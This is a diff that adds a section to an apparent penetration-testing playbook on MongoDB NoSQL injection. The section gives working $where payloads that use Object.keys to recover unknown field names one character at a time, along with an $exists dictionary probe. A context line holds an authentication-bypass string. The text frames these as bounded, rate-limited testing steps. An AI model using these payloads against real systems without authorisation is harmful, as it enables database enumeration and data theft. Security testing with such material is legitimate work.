@@ -137,6 +137,27 @@ admin'||'1'=='1
 Prefer operator/`$regex` injection over `$where` — it is benign, cheaper, and usually not disabled.
 
 ---
+## Extended arsenal — unknown FIELD-NAME enumeration (`$where` + `Object.keys`)
+
+`$regex` (above) extracts field VALUES; this recovers the field NAMES themselves when the schema is unknown
+(the "extract unknown fields" case). Use `$where` + `Object.keys(this)` as a bounded boolean char-walk —
+benign (a true/false differential per guess), never a document dump:
+```
+# does any field name start with 'p'?  (true/false differential = the oracle)
+{"$where":"Object.keys(this).some(k=>/^p/.test(k))"}
+# walk the i-th key one char at a time (bounded):
+{"$where":"(Object.keys(this)[0]||'').match(/^.{0}a/)!=null"}   # 1st key, 1st char == 'a'?
+{"$where":"(Object.keys(this)[0]||'').match(/^.{1}d/)!=null"}   # 1st key, 2nd char == 'd'? ...
+# length-bound the key first to keep the walk short:
+{"$where":"(Object.keys(this)[0]||'').length==8"}
+# $exists dictionary-probe (no $where needed — works when server-side JS is disabled):
+{"guessedField":{"$exists":true}}                               # true => that field name is real
+```
+Bounded + benign: confirm a field NAME (or a short marker), cap the request count, rate-limit; never enumerate
+the whole document or walk a secret/hash-bearing field. Prefer the `$exists` dictionary probe when `$where`
+is disabled — it needs no server-side JS. (Ladder rung `field-name-enum`; see scripts/escalation.py.)
+
+---
 ## Extended arsenal — aggregation / `$function` / mapReduce (feasibility only)
 
 If user input reaches an aggregation pipeline, operators there can be abused. Note feasibility and hand any
